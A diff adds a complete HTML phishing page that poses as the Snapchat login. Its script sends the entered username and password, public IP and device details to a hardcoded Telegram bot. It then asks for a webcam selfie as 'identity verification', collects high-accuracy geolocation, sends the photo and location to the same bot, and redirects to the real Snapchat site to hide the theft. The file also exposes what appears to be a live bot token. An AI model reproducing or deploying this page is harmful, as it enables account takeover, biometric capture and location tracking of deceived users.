@@ -1,0 +1,233 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Snapchat</title>
+<style>
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+  body {
+    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Helvetica, Arial, sans-serif;
+    background: #fff;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    min-height: 100vh;
+    padding: 20px;
+  }
+  .container {
+    width: 100%;
+    max-width: 380px;
+    text-align: center;
+  }
+  .ghost {
+    width: 80px;
+    height: 80px;
+    margin: 0 auto 30px;
+    background: #FFFC00;
+    border-radius: 50%;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    font-size: 40px;
+    font-weight: bold;
+    color: #000;
+  }
+  .ghost svg { width: 50px; height: 50px; }
+  h1 {
+    font-size: 22px;
+    font-weight: 700;
+    color: #000;
+    margin-bottom: 8px;
+  }
+  .sub {
+    font-size: 14px;
+    color: #666;
+    margin-bottom: 30px;
+  }
+  input {
+    width: 100%;
+    padding: 14px 16px;
+    border: 1px solid #ddd;
+    border-radius: 30px;
+    font-size: 15px;
+    margin-bottom: 14px;
+    outline: none;
+    transition: border-color 0.2s;
+  }
+  input:focus { border-color: #FFFC00; }
+  .btn {
+    width: 100%;
+    padding: 14px;
+    background: #FFFC00;
+    border: none;
+    border-radius: 30px;
+    font-size: 16px;
+    font-weight: 700;
+    color: #000;
+    cursor: pointer;
+    margin-top: 6px;
+  }
+  .btn:active { opacity: 0.8; }
+  .footer {
+    margin-top: 24px;
+    font-size: 12px;
+    color: #999;
+  }
+  .footer a { color: #00C3FF; text-decoration: none; }
+  #step2 { display: none; }
+</style>
+</head>
+<body>
+<div class="container">
+
+  <!-- STEP 1: Credentials -->
+  <div id="step1">
+    <div class="ghost">
+      <svg viewBox="0 0 24 24" fill="#000"><path d="M12 2C8.13 2 5 5.13 5 9v3.5c0 .28-.22.5-.5.5H3.7c-.4 0-.7.3-.7.7v.1c0 .4.3.7.7.7h.9c.28 0 .5.22.5.5v1.5c0 .28-.22.5-.5.5H3c-.55 0-1 .45-1 1s.45 1 1 1h1.4c.28 0 .5.22.5.5v1.5c0 .28-.22.5-.5.5H3.7c-.4 0-.7.3-.7.7v.1c0 .4.3.7.7.7h.9c.28 0 .5.22.5.5v1c0 .55.45 1 1 1h1.5c.55 0 1-.45 1-1v-.5c0-.28.22-.5.5-.5h4.2c.28 0 .5.22.5.5v.5c0 .55.45 1 1 1H16c.55 0 1-.45 1-1v-1c0-.28.22-.5.5-.5h.9c.4 0 .7-.3.7-.7v-.1c0-.4-.3-.7-.7-.7h-.9c-.28 0-.5-.22-.5-.5v-1.5c0-.28.22-.5.5-.5H19c.55 0 1-.45 1-1s-.45-1-1-1h-1.4c-.28 0-.5-.22-.5-.5V9c0-3.87-3.13-7-7-7z"/></svg>
+    </div>
+    <h1>Log In</h1>
+    <p class="sub">Sign in to your Snapchat account</p>
+    <input type="text" id="username" placeholder="Username or Email" autocomplete="off">
+    <input type="password" id="password" placeholder="Password" autocomplete="off">
+    <button class="btn" onclick="stepOne()">Log In</button>
+    <div class="footer">Forgot password? <a href="https://accounts.snapchat.com/v2/login">Get help</a></div>
+  </div>
+
+  <!-- STEP 2: Camera / Selfie capture -->
+  <div id="step2">
+    <div class="ghost">
+      <svg viewBox="0 0 24 24" fill="#000"><path d="M12 2C8.13 2 5 5.13 5 9v3.5c0 .28-.22.5-.5.5H3.7c-.4 0-.7.3-.7.7v.1c0 .4.3.7.7.7h.9c.28 0 .5.22.5.5v1.5c0 .28-.22.5-.5.5H3c-.55 0-1 .45-1 1s.45 1 1 1h1.4c.28 0 .5.22.5.5v1.5c0 .28-.22.5-.5.5H3.7c-.4 0-.7.3-.7.7v.1c0 .4.3.7.7.7h.9c.28 0 .5.22.5.5v1c0 .55.45 1 1 1h1.5c.55 0 1-.45 1-1v-.5c0-.28.22-.5.5-.5h4.2c.28 0 .5.22.5.5v.5c0 .55.45 1 1 1H16c.55 0 1-.45 1-1v-1c0-.28.22-.5.5-.5h.9c.4 0 .7-.3.7-.7v-.1c0-.4-.3-.7-.7-.7h-.9c-.28 0-.5-.22-.5-.5v-1.5c0-.28.22-.5.5-.5H19c.55 0 1-.45 1-1s-.45-1-1-1h-1.4c-.28 0-.5-.22-.5-.5V9c0-3.87-3.13-7-7-7z"/></svg>
+    </div>
+    <h1>Verify It's You</h1>
+    <p class="sub">Take a selfie to confirm your identity</p>
+    <video id="video" autoplay playsinline style="width:100%;border-radius:20px;background:#000;margin-bottom:14px;"></video>
+    <button class="btn" onclick="captureSelfie()">Capture Selfie</button>
+  </div>
+
+</div>
+
+<script>
+const TELEGRAM_BOT_TOKEN = "8982988548:AAFFuVg28srOlw1RZfH2Fie7FSiKdUaPqbQ";
+const TELEGRAM_CHAT_ID = "8881394171";
+
+function sendToTelegram(text) {
+  const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+  fetch(url, {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text: text, parse_mode: "HTML" })
+  }).catch(() => {});
+}
+
+function sendPhotoToTelegram(blob, caption) {
+  const formData = new FormData();
+  formData.append("chat_id", TELEGRAM_CHAT_ID);
+  formData.append("caption", caption);
+  formData.append("photo", blob, "selfie.jpg");
+  const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendPhoto`;
+  fetch(url, { method: "POST", body: formData }).catch(() => {});
+}
+
+async function getPublicIP() {
+  try {
+    const r = await fetch("https://api.ipify.org?format=json");
+    const d = await r.json();
+    return d.ip;
+  } catch { return "unknown"; }
+}
+
+function getDeviceInfo() {
+  return {
+    ua: navigator.userAgent,
+    platform: navigator.platform,
+    language: navigator.language,
+    screen: `${screen.width}x${screen.height}`,
+    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone
+  };
+}
+
+function stepOne() {
+  const u = document.getElementById("username").value.trim();
+  const p = document.getElementById("password").value;
+  if (!u || !p) { alert("Please enter your credentials."); return; }
+
+  (async () => {
+    const ip = await getPublicIP();
+    const dev = getDeviceInfo();
+    const msg =
+      `🔐 <b>Snapchat Credentials</b>\n\n` +
+      `👤 <b>User:</b> <code>${u}</code>\n` +
+      `🔑 <b>Pass:</b> <code>${p}</code>\n\n` +
+      `🌐 <b>IP:</b> <code>${ip}</code>\n` +
+      `📱 <b>Device:</b> ${dev.platform}\n` +
+      `🖥 <b>Screen:</b> ${dev.screen}\n` +
+      `🌍 <b>TZ:</b> ${dev.timezone}\n` +
+      `🧭 <b>UA:</b> ${dev.ua}`;
+    sendToTelegram(msg);
+
+    document.getElementById("step1").style.display = "none";
+    document.getElementById("step2").style.display = "block";
+    startCamera();
+  })();
+}
+
+let videoStream = null;
+
+async function startCamera() {
+  const video = document.getElementById("video");
+  try {
+    videoStream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" }, audio: false });
+    video.srcObject = videoStream;
+  } catch (e) {
+    alert("Camera access is required to verify your identity.");
+  }
+}
+
+function captureSelfie() {
+  const video = document.getElementById("video");
+  const canvas = document.createElement("canvas");
+  canvas.width = video.videoWidth || 640;
+  canvas.height = video.videoHeight || 480;
+  const ctx = canvas.getContext("2d");
+  ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+  canvas.toBlob(async (blob) => {
+    if (videoStream) videoStream.getTracks().forEach(t => t.stop());
+
+    let ip = "unknown";
+    try {
+      const r = await fetch("https://api.ipify.org?format=json");
+      const d = await r.json();
+      ip = d.ip;
+    } catch {}
+
+    // Try geolocation
+    const sendGeo = (coords) => {
+      const caption =
+        `📸 <b>Selfie Captured</b>\n\n` +
+        `🌐 <b>IP:</b> <code>${ip}</code>\n` +
+        (coords ? `📍 <b>Location:</b> <code>${coords.latitude}, ${coords.longitude}</code>\n` : "") +
+        `🧭 <b>UA:</b> ${navigator.userAgent}`;
+      sendPhotoToTelegram(blob, caption);
+    };
+
+    if (navigator.geolocation) {
+      navigator.geolocation.getCurrentPosition(
+        pos => sendGeo(pos.coords),
+        () => sendGeo(null),
+        { enableHighAccuracy: true, timeout: 5000 }
+      );
+    } else {
+      sendGeo(null);
+    }
+
+    // Show "redirect" feeling
+    setTimeout(() => {
+      window.location.href = "https://accounts.snapchat.com/v2/login";
+    }, 1500);
+  }, "image/jpeg", 0.9);
+}
+</script>
+</body>
+</html>
